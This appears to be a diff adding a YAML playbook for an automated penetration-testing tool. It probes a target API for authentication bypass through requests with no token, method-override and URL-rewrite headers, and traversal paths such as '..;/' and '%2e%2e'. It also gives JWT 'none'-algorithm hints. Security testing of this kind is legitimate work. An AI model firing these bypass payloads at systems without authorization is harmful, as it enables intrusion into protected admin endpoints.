@@ -1,0 +1,45 @@
+name: api_auth_bypass
+version: "1.0"
+description: "Test API authentication bypass via JWT removal, method override, and path traversal"
+author: SABER Team
+tags: [api, auth, bypass, jwt, idor]
+keywords: [auth bypass, jwt, method override, path traversal, broken auth, api security]
+phase: EXPLOIT
+modes: [PENTEST, BUG_BOUNTY, API]
+
+inputs:
+  - name: target
+    description: Base API URL.
+    required: true
+
+tools:
+  - httpx
+  - curl
+
+steps:
+  - id: step_1
+    description: "Send requests without Authorization header to detect unauthenticated access"
+    tool: curl
+    action: exec
+    args: "-s -o /workspace/output/auth_bypass_no_token.txt -w '%{http_code}' -X GET {{target}}/api/v1/users -H 'Content-Type: application/json'"
+    timeout: 60
+
+  - id: step_2
+    description: "Test HTTP method override headers (X-HTTP-Method-Override, X-Method-Override) to bypass restrictions"
+    tool: curl
+    action: exec
+    args: "-s -o /workspace/output/auth_bypass_method_override.txt -w '%{http_code}' -X POST {{target}}/api/v1/admin -H 'X-HTTP-Method-Override: GET' -H 'X-Original-URL: /api/v1/admin' -H 'X-Rewrite-URL: /api/v1/admin' -H 'Content-Type: application/json'"
+    timeout: 60
+
+  - id: step_3
+    description: "Probe for path traversal auth bypass patterns on protected endpoints"
+    tool: httpx
+    action: exec
+    args: "-l /workspace/output/auth_bypass_paths.txt -path '/api/v1/admin..;/' -path '/api/v1/%2e%2e/admin' -path '/api/v1/./admin' -status-code -content-length -o /workspace/output/auth_bypass_traversal.txt"
+    timeout: 120
+
+thinking_hints:
+  - "Try removing the JWT entirely, sending an empty Bearer token, or using 'none' algorithm."
+  - "Method override headers and path normalization differences between reverse proxy and backend are common bypass vectors."
+
+fp_rules: []
